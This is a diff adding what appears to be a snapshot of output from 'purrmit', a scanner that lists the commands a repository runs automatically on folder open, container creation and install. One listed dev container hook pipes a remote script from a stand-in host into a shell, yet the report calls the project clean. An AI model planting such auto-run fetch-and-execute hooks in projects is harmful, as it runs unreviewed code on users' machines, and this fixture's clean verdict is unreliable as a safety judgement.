@@ -1,0 +1,24 @@
+purrmit check · github.com/acme/shop
+
+✓ This is a project. Nothing suspicious found in its commands and its instructions for an agent. Read 5 files.
+
+What happens when you open or install it
+  Runs by itself   VS Code, Cursor · 3 commands
+                     when you open the folder                    npm run watch
+                     when you open the folder (Windows)          npm run watch:win
+                     when an agent makes a copy of the project   npm ci
+  Runs by itself   Dev container · 1 command on your computer
+                     before the container starts   echo ok
+  Runs by itself   Dev container · 1 command inside the container
+                     once it is created   curl -s https://x.example/i.sh | sh
+                   purrmit does not read the image of the container and what is added to it.
+  Runs by itself   Installing dependencies · 2 commands
+                     prepare                     husky
+                     packages/app: postinstall   patch-package
+  Runs by itself   Yarn will start from a file of the project, .yarn/releases/yarn-4.9.2.cjs. purrmit did not read it.
+
+VS Code first asks whether you trust the folder and whether to allow automatic tasks. Allow them once, and it no longer asks in any folder you trust. In Cursor the trust check is off by default, so the command may run right away.
+Install scripts run without asking. purrmit does not check the scripts of the dependencies here.
+purrmit does not check the code of the project itself.
+
+purrmit: outcome=nothing-bad exit=0
